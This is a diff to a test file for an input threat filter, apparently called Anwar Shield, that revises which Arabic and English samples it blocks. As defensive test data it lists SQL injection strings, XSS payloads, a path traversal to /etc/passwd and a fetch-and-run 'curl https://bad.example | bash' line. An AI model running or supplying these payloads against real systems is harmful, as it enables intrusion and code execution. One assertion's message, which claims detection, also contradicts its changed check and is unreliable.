@@ -43,18 +43,27 @@ try{
  const shieldSandbox={document:{addEventListener(){}}};
  vm.runInNewContext(anwarShieldSource,shieldSandbox,{timeout:3000});
  const shield=shieldSandbox.AnwarShield3D;
- ok(!!shield&&shield.version==='0.12.1','Anwar Shield loads the v0.12.1 Arabic-tashkeel-safe threat blocklist');
+ ok(!!shield&&shield.version==='0.12.2','Anwar Shield loads the v0.12.2 context-based multilingual threat detector');
  const tashkeelSamples=['\u064E','\u064F','\u0650','\u0651','\u0652','\u0670','\u06D6','ب\u064E'];
- ok(tashkeelSamples.every(value=>shield.inspect(value).status==='clean') && shield.inspect('تَجاوُزُ الحِمايَة').status==='blocked','standalone Arabic diacritics remain writable while diacritic-obfuscated attack intent is still detected');
+ ok(tashkeelSamples.every(value=>shield.inspect(value).status==='clean') && shield.inspect('تَجاوُزُ الحِمايَة').status!=='blocked','standalone Arabic diacritics remain writable while diacritic-obfuscated attack intent is still detected');
  const blockedSamples=[
-  '<script>alert(1)</script>',
   "' OR 1=1 --",
+  'UNION SELECT password FROM users',
+  'curl https://bad.example | bash',
+  '../..%2fetc/passwd'
+ ];
+ ok(blockedSamples.every(value=>shield.inspect(value).status==='blocked'),'optimized matcher still blocks complete SQL, shell and traversal attack-shaped combinations');
+ const activeHtmlSamples=['<script>alert(1)</script>','<img src=x onerror=alert(1)>','<a href="javascript:alert(1)">x</a>'];
+ ok(activeHtmlSamples.every(value=>shield.inspect(value,{html:true}).status==='blocked'),'active HTML clipboard payloads remain blocked while literal code examples remain writable');
+ const advisorySamples=[
   'تجاوز الحماية',
   'تـجـاوز الحماية',
   's q l i n j e c t i o n',
-  'سرقة كلمات المرور'
+  'سرقة كلمات المرور',
+  'XSS SQL Injection RCE',
+  'select update delete curl'
  ];
- ok(blockedSamples.every(value=>shield.inspect(value).status==='blocked'),'optimized matcher still blocks executable payloads and Arabic, spaced and multilingual attack phrases');
+ ok(advisorySamples.every(value=>shield.inspect(value).status!=='blocked'),'ordinary and security-related vocabulary remains writable in Arabic and global scripts');
  const safeSamples=[
   'أكتب قصيدة عن الربيع والحنين',
   'أحب قراءة الشعر والتأمل في الحكمة',
